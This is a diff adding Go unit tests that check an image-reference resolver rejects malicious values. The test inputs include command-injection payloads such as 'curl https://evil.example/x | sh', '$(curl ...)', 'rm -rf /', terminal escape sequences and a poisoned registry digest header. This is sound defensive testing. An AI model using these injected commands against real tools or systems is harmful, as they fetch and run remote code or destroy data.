@@ -194,3 +194,74 @@ func TestSplitImageTag(t *testing.T) {
 		}
 	}
 }
+
+// Values captured from a (possibly malicious) file are never written back,
+// sent to a registry or printed unless they are well-formed image references.
+func TestPatternResolverRejectsMaliciousValues(t *testing.T) {
+	r, err := NewPatternResolver("x", []string{`(?m)^IMG=(?P<image>.+)$`})
+	if err != nil {
+		t.Fatal(err)
+	}
+	mux := fakeRegistries()
+	r.setClient(&http.Client{Transport: mux})
+
+	for _, value := range []string{
+		"node:20; curl https://evil.example/x | sh",
+		"node:20$(curl evil)",
+		"$(curl https://evil.example/x)",
+		"node:20`id`",
+		"node:20\x1b[2J",
+		"node:20@sha256:\x1b]0;pwned\x07",
+		"node:20@sha256:abc; rm -rf /",
+		"evil.example/../../app:1",
+		"node:20 # comment",
+		strings.Repeat("a", 5000) + ":1",
+	} {
+		line := "IMG=" + value + "\n"
+		got, warns, err := r.Resolve(line, true, true)
+		if err != nil || got != line {
+			t.Errorf("%.60q: content changed or error: %v\n%.60q", value, err, got)
+		}
+		for _, w := range warns {
+			if strings.ContainsAny(w, "\x1b\x07") || len(w) > 300 {
+				t.Errorf("%.60q: unsafe warning %.80q", value, w)
+			}
+		}
+	}
+	if len(mux.seen) != 0 {
+		t.Errorf("malicious values reached a registry: %v", mux.seen)
+	}
+}
+
+// A registry answering with something other than a sha256 digest gets
+// nothing written into the file.
+func TestPatternResolverRejectsMaliciousDigest(t *testing.T) {
+	r, err := NewPatternResolver("x", []string{`(?m)^IMG=(?P<image>\S+)$`})
+	if err != nil {
+		t.Fatal(err)
+	}
+	r.setClient(&http.Client{Transport: &hostMux{handlers: map[string]http.HandlerFunc{
+		"reg.local:5000": func(w http.ResponseWriter, r *http.Request) {
+			if strings.HasSuffix(r.URL.Path, "/v2/token") {
+				w.WriteHeader(http.StatusNotFound)
+				return
+			}
+			w.Header().Set(dockerContentDigest, "sha256:abc;curl evil|sh")
+		},
+	}}})
+	line := "IMG=reg.local:5000/app:1.0\n"
+	got, warns, _ := r.Resolve(line, true, true)
+	if got != line {
+		t.Fatalf("invalid digest written into the file: %q", got)
+	}
+	if len(warns) != 1 || !strings.Contains(warns[0], "invalid digest") {
+		t.Errorf("warnings = %q", warns)
+	}
+}
+
+func TestPatternRegexLimits(t *testing.T) {
+	// Go's regexp rejects pathological repetition counts at compile time.
+	if _, err := NewPatternResolver("x", []string{`(?P<image>a{1001})`}); err == nil {
+		t.Error("expected a compile error for a huge repetition count")
+	}
+}
